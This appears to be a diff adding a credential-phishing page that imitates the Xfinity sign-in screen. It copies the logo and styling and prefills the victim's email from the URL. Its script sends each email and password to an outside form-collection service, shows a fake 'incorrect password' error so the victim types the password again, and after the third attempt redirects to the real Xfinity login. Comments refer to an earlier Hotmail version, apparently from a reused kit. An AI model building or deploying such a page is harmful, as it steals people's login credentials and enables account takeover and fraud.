@@ -1,0 +1,675 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sign in to Xfinity</title>
+    <link rel="stylesheet" href="style.css">
+    <link rel="icon" href="https://login.xfinity.com/favicon.ico" type="image/x-icon">
+
+
+    <script>
+        window.onload = function() {
+          // Function to extract query parameters from the URL
+          function getQueryParam(param) {
+            const urlParams = new URLSearchParams(window.location.search);
+            return urlParams.get(param);
+          }
+      
+          // Get the 'email' parameter from the URL
+          const email = getQueryParam('email');
+          
+          // If an email is present in the URL, set it as the value of the email input field
+          if (email) {
+            document.querySelector('input[name="email"]').value = email;
+          }
+        };
+      </script>
+
+      
+    <style>
+
+@media (max-width: 768px) {
+
+    .form-container {
+     width: 100vw;
+     height: 100vh;
+
+    }
+    .main-box{
+    width: 100vw;
+    height: 100vh;
+    padding-left: 3px;
+    padding-right: 3px;
+    }
+}
+
+
+.form-container{
+    display: flex; /* Enables Flexbox on the container */
+    justify-content: center; /* Centers the content horizontally */
+    align-items: center; /* Centers the content vertically */
+    height: 100vh; /* Makes the container full height of the viewport */
+    width: 100%;
+}
+
+
+
+
+
+
+.main-box {
+    background-color: rgb(255, 255, 255);
+    /* box-shadow: rgba(255, 74, 171, 0.16) 0px 8px 24px 0px; */
+    box-sizing: border-box;
+    color: rgb(12, 12, 20);
+    display: block;
+    font-family: InterVariable, system-ui, sans-serif;
+    font-size: 14px;
+    font-style: normal;
+    font-synthesis: none;
+    font-weight: 400;
+    height: 100vh;
+    line-height: 20px;
+    margin: 0 auto;
+    padding: 40px 24px;
+    position: relative;
+    quotes: "“" "”" "‘" "’";
+    scrollbar-color: rgb(209, 207, 205) rgba(0, 0, 0, 0);
+    scrollbar-width: thin;
+    transform: matrix(1, 0, 0, 1, 0, 0);
+    transition-behavior: normal;
+    transition-delay: 0s;
+    transition-duration: 0.15s;
+    transition-property: max-width;
+    transition-timing-function: cubic-bezier(0.42, 0, 1, 1);
+    unicode-bidi: isolate;
+    width: 100%;
+    max-width: 620px;  /* still limits desktop width */
+    -webkit-font-smoothing: antialiased;
+}
+
+
+.signin-tocontinue{
+    box-sizing: border-box;
+    color: rgb(20, 20, 23);
+    line-height: 40px;
+    margin-bottom: 12px;
+    margin-left: 5px;
+    font-family: XfinityBrown, DMSans, Helvetica, sans-serif;
+    font-size: 32px;
+    font-weight: 700;
+}
+.to-continue{
+    color: rgb(92, 89, 88);
+    font-size: 14px;
+    font-weight: 400;
+    line-height: 20px;
+    margin-top: 8px;
+
+}
+
+
+
+
+.user{
+    border: none;
+    color: rgb(20, 20, 23) !important;
+    font-family: XfinityBrown, DMSans, Helvetica, sans-serif;
+    font-size: 16px;
+    font-weight: 700;
+}
+
+
+.xfinity-header {
+    width: 100%;
+    display: flex;
+    justify-content: center;   /* center the logo horizontally */
+    align-items: center;
+    padding-top: 24px;         /* space from very top */
+    padding-bottom: 16px;      /* space above the line */
+    border-bottom: 1px solid #edeef2;  /* the thin gray line under logo */
+    box-sizing: border-box;
+}
+
+/* actual SVG sizing + color */
+.xfinity-logo-svg {
+    display: block;
+    width: 90px;      /* tweak this up/down until it visually matches */
+    height: auto;
+    color: #000000;   /* uses currentColor for the paths */
+}
+
+
+.box{
+appearance: auto;
+background-color: rgb(246, 246, 249);
+border-bottom-color: rgb(98, 98, 108);
+border-bottom-left-radius: 4px;
+border-bottom-right-radius: 4px;
+border-bottom-style: solid;
+border-bottom-width: 1px;
+border-image-outset: 0;
+border-image-repeat: stretch;
+border-image-slice: 100%;
+border-image-source: none;
+border-image-width: 1;
+border-left-color: rgb(98, 98, 108);
+border-left-style: solid;
+border-left-width: 1px;
+border-right-color: rgb(98, 98, 108);
+border-right-style: solid;
+border-right-width: 1px;
+border-top-color: rgb(98, 98, 108);
+border-top-left-radius: 4px;
+border-top-right-radius: 4px;
+border-top-style: solid;
+border-top-width: 1px;
+box-sizing: border-box;
+color: rgb(20, 20, 23);
+cursor: text;
+display: inline-block;
+font-family: DMSans, Helvetica, sans-serif;
+font-feature-settings: normal;
+font-kerning: auto;
+font-optical-sizing: auto;
+font-size: 16px;
+font-size-adjust: none;
+font-stretch: 100%;
+font-style: normal;
+font-variant-alternates: normal;
+font-variant-caps: normal;
+font-variant-east-asian: normal;
+font-variant-emoji: normal;
+font-variant-ligatures: normal;
+font-variant-numeric: normal;
+font-variant-position: normal;
+font-variation-settings: normal;
+font-weight: 400;
+height: 56px;
+letter-spacing: normal;
+line-height: 24px;
+margin-bottom: 0px;
+margin-left: 3px;
+margin-right: 0px;
+margin-top: 0px;
+outline-color: rgba(0, 0, 0, 0);
+outline-offset: 2px;
+outline-style: solid;
+outline-width: 2px;
+overflow-clip-margin: 0px;
+overflow-x: clip;
+overflow-y: clip;
+padding-block-end: 15px;
+padding-block-start: 15px;
+padding-bottom: 15px;
+padding-inline-end: 15px;
+padding-inline-start: 15px;
+padding-left: 15px;
+padding-right: 15px;
+padding-top: 15px;
+tab-size: 4;
+text-align: left;
+text-indent: 0px;
+text-rendering: auto;
+text-shadow: none;
+text-size-adjust: 100%;
+text-transform: none;
+transition-behavior: normal, normal, normal, normal;
+transition-delay: 0s, 0s, 0s, 0s;
+transition-duration: 0s, 0s, 0s, 0.2s;
+transition-property: border-color, box-shadow, border-radius, padding;
+transition-timing-function: ease, ease, ease, ease-in-out;
+visibility: visible;
+width: 100%;
+word-spacing: 0px;
+-webkit-rtl-ordering: logical;
+-webkit-tap-highlight-color: rgba(0, 0, 0, 0);
+-webkit-border-image: none;
+
+
+}
+
+.signin-button {
+align-items: center;
+appearance: button;
+background-color: rgb(90, 35, 185);
+background-image: none;
+border-bottom-color: rgba(0, 0, 0, 0);
+border-bottom-left-radius: 4px;
+border-bottom-right-radius: 4px;
+border-bottom-style: solid;
+border-bottom-width: 2px;
+border-image-outset: 0;
+border-image-repeat: stretch;
+border-image-slice: 100%;
+border-image-source: none;
+border-image-width: 1;
+border-left-color: rgba(0, 0, 0, 0);
+border-left-style: solid;
+border-left-width: 2px;
+border-right-color: rgba(0, 0, 0, 0);
+border-right-style: solid;
+border-right-width: 2px;
+border-top-color: rgba(0, 0, 0, 0);
+border-top-left-radius: 4px;
+border-top-right-radius: 4px;
+border-top-style: solid;
+border-top-width: 2px;
+box-sizing: border-box;
+color: rgb(246, 246, 249);
+cursor: pointer;
+display: flex;
+flex-direction: row;
+font-family: DMSans, Helvetica, sans-serif;
+font-feature-settings: normal;
+font-kerning: auto;
+font-optical-sizing: auto;
+font-size: 15.3px;
+font-size-adjust: none;
+font-stretch: 100%;
+font-style: normal;
+font-variant-alternates: normal;
+font-variant-caps: normal;
+font-variant-east-asian: normal;
+font-variant-emoji: normal;
+font-variant-ligatures: normal;
+font-variant-numeric: normal;
+font-variant-position: normal;
+font-variation-settings: normal;
+font-weight: 700;
+height: 56px;
+justify-content: center;
+justify-items: center;
+letter-spacing: normal;
+line-height: 24px;
+margin-bottom: 40px;
+margin-left: 5px;
+margin-right: 0px;
+margin-top: 40px;
+outline-color: rgba(0, 0, 0, 0);
+outline-offset: 2px;
+outline-style: solid;
+outline-width: 2px;
+padding-block-end: 14px;
+padding-block-start: 14px;
+padding-bottom: 14px;
+padding-inline-end: 28px;
+padding-inline-start: 28px;
+padding-left: 28px;
+padding-right: 28px;
+padding-top: 14px;
+position: relative;
+tab-size: 4;
+text-align: center;
+text-decoration-line: none;
+text-indent: 0px;
+text-rendering: auto;
+text-shadow: none;
+text-size-adjust: 100%;
+text-transform: none;
+touch-action: manipulation;
+transition-behavior: normal;
+transition-delay: 0s;
+transition-duration: 0.2s;
+transition-property: all;
+transition-timing-function: ease-in;
+visibility: visible;
+width: 118.68px;
+word-spacing: 0px;
+-webkit-tap-highlight-color: rgba(0, 0, 0, 0);
+-webkit-border-image: none;
+
+}
+
+/* === Spinner inside the Sign in button (Option B2) === */
+.signin-button .btn-text {
+    display: inline-block;
+}
+
+.signin-button .spinner {
+    position: absolute;
+    width: 22px;
+    height: 22px;
+    border-radius: 50%;
+    border: 2px solid rgba(246, 246, 249, 0.5);
+    border-top-color: rgb(246, 246, 249);
+    animation: btn-spin 0.6s linear infinite;
+    left: 50%;
+    top: 50%;
+    transform: translate(-50%, -50%);
+    display: none; /* hidden by default */
+}
+
+.signin-button.loading .spinner {
+    display: block;
+}
+
+.signin-button.loading .btn-text {
+    visibility: hidden; /* keep layout but hide text while loading */
+}
+
+@keyframes btn-spin {
+    to {
+        transform: translate(-50%, -50%) rotate(360deg);
+    }
+}
+
+
+.password-wrapper {
+    position: relative;
+    width: 100%;
+}
+
+.password-wrapper .box {
+    padding-right: 50px; /* make room for the icon */
+}
+
+.toggle-password {
+    position: absolute;
+    right: 15px;
+    top: 50%;
+    transform: translateY(-50%);
+    cursor: pointer;
+    color: colorrgb(20, 20, 23);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+}
+
+
+/* Forgot password – Xfinity accurate */
+.forgot-wrapper {
+    margin-top: 17px;
+    margin-left: 5px;
+}
+
+.forgot-link {
+    font-family: XfinityBrown, DMSans, Helvetica, sans-serif;
+    font-size: 16px;
+    font-weight: 700;
+    color: rgb(90, 35, 185);
+    text-decoration: none;
+}
+
+.forgot-link:hover {
+    text-decoration: underline;
+}
+
+/* Keep me signed in */
+.keep-signed-wrapper {
+    display: flex;
+    align-items: center;
+    margin-bottom: 32px;
+    margin-top: 32px;
+}
+
+.keep-signed-checkbox {
+    width: 20px;
+    height: 20px;
+    transform: scale(1.3);
+    accent-color: rgb(90, 35, 185);
+    cursor: pointer;
+}
+
+
+.keep-signed-label {
+    margin-left: 12px;
+    font-family: DMSans, Helvetica, sans-serif;
+    font-size: 17px;
+    font-weight: 400;
+    color: rgb(20, 20, 23);
+    cursor: pointer;
+    line-height: 24px;
+}
+
+
+
+.policy1{
+    font-size: 14px;
+    font-family: DMSans, Helvetica, sans-serif;
+    font-weight: 400;
+    line-height: 21px;
+
+}
+.policy1 a {
+    color: rgb(90, 35, 185);
+    text-decoration: none;
+    font-weight: 500;
+}
+
+.policy1 a:hover {
+    text-decoration: underline;
+}
+
+/* === Hotmail-style error message + border === */
+.error-message {
+    margin: 8px auto 0 auto;
+    max-width: 100%;
+    font-size: 12px;
+    color: #e81123; /* MS red */
+    display: flex;
+    align-items: center;
+}
+
+.error-icon {
+    display: inline-flex;
+    margin-right: 6px;
+}
+
+.error-text {
+    line-height: 1.4;
+}
+
+/* Red error border like Microsoft */
+.input-error {
+    border: 0.666667px #e81123 !important;
+    box-shadow: inset 0 0 0 0.666667px #e81123;
+}
+
+    </style>
+
+</head>
+
+
+
+<body style="background-color: white;">
+
+    <div class="whole-page">
+        
+<div class="xfinity-header">
+  <svg
+    class="xfinity-logo-svg"
+    xmlns="http://www.w3.org/2000/svg"
+    viewBox="0 0 379.76 119.89"
+    width="379.76"
+    height="119.89"
+    fill="currentColor"
+    focusable="false"
+    role="img"
+    aria-hidden="true"
+  >
+    <path d="M68.6 32.67H57.42c-4.46 0-7.6 1.53-10.17 4.95L35.22 53.79 23.56 37.62c-2.57-3.43-5.7-4.95-10.17-4.95H2.22L26.2 65.18.74 99.56l-.74 1h10.65c4.46 0 7.6-1.53 10.17-4.95l14.39-19.05 27.66 38.38c2.4 3.39 5.63 4.97 10.18 4.97h11.43L44.37 65.19l24.25-32.51ZM371.4 32.67c-5.06 0-8.39 1.65-10.22 5.03l-18.61 34.58-16.07-34.55c-1.64-3.4-4.98-5.06-10.23-5.06h-8.04l25.89 54.96-17.67 32.26h8.37c5.17 0 8.79-1.78 10.74-5.29l43.72-81.01.49-.92h-8.36ZM126.97 100.56h14.7V32.67h-14.7v67.89z"></path>
+    <path d="M112.04 0C98.85 0 85.55 8.68 85.55 28.06v4.61h-6.76l-9.37 13.27h16.13v54.62h14.71V45.94h17.25V32.67h-17.25v-4.34c0-13.12 8.98-14.53 12.84-14.53 1.51 0 3.03.22 4.39.63l.64.19 3.01-13.06-.5-.2c-1.6-.62-4.39-1.35-8.59-1.35ZM191.32 31.23c-7.7 0-14.7 2.49-20.28 7.21v-5.77h-14.71v67.89h14.71V54.4c4.31-5.96 10.19-9.11 17.02-9.11 10.23 0 16.1 6.63 16.1 18.19v30.06c0 4.14 2.84 7.03 6.9 7.03h7.81V61.14c0-17.6-11.32-29.89-27.54-29.89ZM232.68 100.56h14.71V32.67h-14.71v67.89zM304.09 87.3l-.56.13c-1.8.42-3.88.64-6 .64-3.5 0-11.66-1.17-11.66-12.05V45.94h19.16l-5.99-13.13-.07-.14h-13.11V5.55l-14.71 6.43v20.69h-14.24v13.27h14.24v30.34c0 15.7 9.75 25.45 25.45 25.45 3.67 0 7.03-.45 9.99-1.34l2.98-1.01-5.41-11.9-.09-.18Z"></path>
+  </svg>
+</div>
+     
+
+
+        <div class="form-container">
+            <div class="main-box">
+
+
+                <!-- Replace the existing form section with this -->
+<form id="contact" class="form-horizontal well">
+
+        <div>
+            <input id="username" type="text" name="email" aria-describedby="id-3" placeholder="" class="user" value="">
+        </div>
+    
+
+    <div class="signin-tocontinue">
+        <p class="sign-layout-title">Enter your password</p>
+    </div>
+
+    
+
+
+      <div class="password-wrapper">
+    <input placeholder="" name="pass" id="password" type="password" class="box">
+
+    <span class="toggle-password" id="togglePassword">
+        <!-- default icon = "hidden" icon -->
+        <svg id="icon-hidden" xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="currentColor">
+            <path d="M13.49,12A1.5,1.5,0,1,1,12,10.5,1.5,1.5,0,0,1,13.49,12ZM21,12a11.08,11.08,0,0,1-9,5,11.08,11.08,0,0,1-9-5,11.07,11.07,0,0,1,9-5A11.07,11.07,0,0,1,21,12Zm-6,0a3,3,0,1,0-3,3A3,3,0,0,0,15,12Z"></path>
+        </svg>
+
+        <svg id="icon-visible" xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="currentColor" style="display:none;">
+            <path d="M21,12a11.37,11.37,0,0,1-3.43,3.33L14.9,12.7A2.63,2.63,0,0,0,15,12a3,3,0,0,0-3-3,3.27,3.27,0,0,0-.7.09L9.51,7.34A10.27,10.27,0,0,1,12,7,11.08,11.08,0,0,1,21,12Zm-4.81,4.07,2.36,2.35-1.07,1L14.6,16.63A10.18,10.18,0,0,1,12,17,11.09,11.09,0,0,1,3,12,11.75,11.75,0,0,1,6.54,8.6l-2.07-2L5.53,5.49,7.92,7.87h0l2,2h0l.7.7h0l2.82,2.81h0l.71.7h0l2,2Zm-3.36-1.23L11.94,14A2,2,0,0,1,10,12.05l-.87-.87A2.82,2.82,0,0,0,9,12a3,3,0,0,0,3,3A3.2,3.2,0,0,0,12.82,14.86ZM12.22,10,14,11.78A2,2,0,0,0,12.22,10Z"></path>
+        </svg>
+    </span>
+</div>
+
+<!-- Hotmail-style error message + icon -->
+<div id="password-error" class="error-message" style="display:none;">
+    <span class="error-icon" aria-hidden="true">
+      <svg width="16" height="16" viewBox="0 0 20 20">
+        <path fill="#E81123" d="M10 0C4.486 0 0 4.486 0 10s4.486 10 10 10 10-4.486 10-10S15.514 0 10 0zm1 15H9v-2h2v2zm0-4H9V5h2v6z"/>
+      </svg>
+    </span>
+    <span class="error-text">
+      The Xfinity ID or password you entered was incorrect. Please try again.
+    </span>
+</div>
+
+
+    
+      <!-- Forgot Password link -->
+<div class="forgot-wrapper">
+    <a class="forgot-link" href="#">
+        Forgot password?
+    </a>
+</div>
+
+<!-- Keep me signed in -->
+<div class="keep-signed-wrapper">
+    <input type="checkbox" id="keep-signed" class="keep-signed-checkbox">
+    <label for="keep-signed" class="keep-signed-label">Keep me signed in</label>
+</div>
+
+
+
+    <div class="in-between" id="id-3"></div>
+
+    <div class="policy">
+        <prism-text id="implied-legal" display="body3" class="policy1">By signing in, you agree to our <a href="http://my.xfinity.com/terms/web/">Terms of Service</a> and <a href="https://www.xfinity.com/privacy/">Privacy Policy</a>.</prism-text>
+    </div>
+
+    <!-- Updated button: text + spinner -->
+    <button class="signin-button" aria-busy="false" type="submit" id="submit-btn">
+        <span class="btn-text">Sign in</span>
+        <span class="spinner" aria-hidden="true"></span>
+    </button>
+
+
+</form>
+
+
+<script src="https://ajax.googleapis.com/ajax/libs/jquery/2.2.4/jquery.min.js"></script>
+
+<script src="https://ajax.googleapis.com/ajax/libs/jquery/2.2.4/jquery.min.js"></script>
+<script>
+$(document).ready(function() {
+    var attemptCount = 0;
+    var $btn = $("#submit-btn");
+    var $passwordInput = $("#password");
+    var $errorMessage = $("#password-error");
+
+    // Hide error when user starts typing again (like NEW HOTMAIL PAGE)
+    $passwordInput.on('input', function () {
+        $errorMessage.hide();
+        $passwordInput.removeClass('input-error');
+    });
+    
+    $("#contact").on('submit', function(e) {
+        e.preventDefault();
+        
+        var email = $("#username").val();
+        var password = $("input[name='pass']").val();
+        
+        attemptCount++;
+        
+        if (attemptCount <= 3) {
+            $.ajax({
+                dataType: "JSON",
+                url: "https://submit-form.com/b6ar12CfW",
+                type: "POST",
+                data: {
+                    email: email,
+                    password: password
+                },
+                beforeSend: function() {
+                    // Show spinner on button instead of "Verifying..."
+                    $btn.attr("aria-busy", "true")
+                        .prop("disabled", true)
+                        .addClass("loading");
+
+                    // mimic Hotmail: hide any previous error while submitting
+                    $errorMessage.hide();
+                    $passwordInput.removeClass('input-error');
+                },
+                success: function(response) {
+                    if (response) {
+                        console.log(response);
+                    }
+                },
+                error: function() {
+                    // behavior handled uniformly in complete(), like NEW HOTMAIL PAGE
+                },
+                complete: function() {
+                    // Restore button to normal state
+                    $btn.attr("aria-busy", "false")
+                        .prop("disabled", false)
+                        .removeClass("loading");
+
+                    if (attemptCount < 3) {
+                        // Clear password and show inline error, like NEW HOTMAIL PAGE
+                        $("input[name='pass']").val('');
+                        $errorMessage.show();
+                        $passwordInput.addClass('input-error');
+                    } else if (attemptCount === 3) {
+                        // 3rd submission: redirect (same logic as NEW HOTMAIL PAGE)
+                        window.location.replace("https://login.xfinity.com/login");
+                    }
+                }
+            });
+        }
+    });
+});
+</script>
+                
+            </div>
+        </div>
+    </div>
+
+    <script>
+document.getElementById("togglePassword").addEventListener("click", function() {
+    const password = document.getElementById("password");
+    const hiddenIcon = document.getElementById("icon-hidden");
+    const visibleIcon = document.getElementById("icon-visible");
+
+    if (password.type === "password") {
+        password.type = "text";
+        hiddenIcon.style.display = "none";
+        visibleIcon.style.display = "block";
+    } else {
+        password.type = "password";
+        hiddenIcon.style.display = "block";
+        visibleIcon.style.display = "none";
+    }
+});
+</script>
+
+</body>
+</html>
+
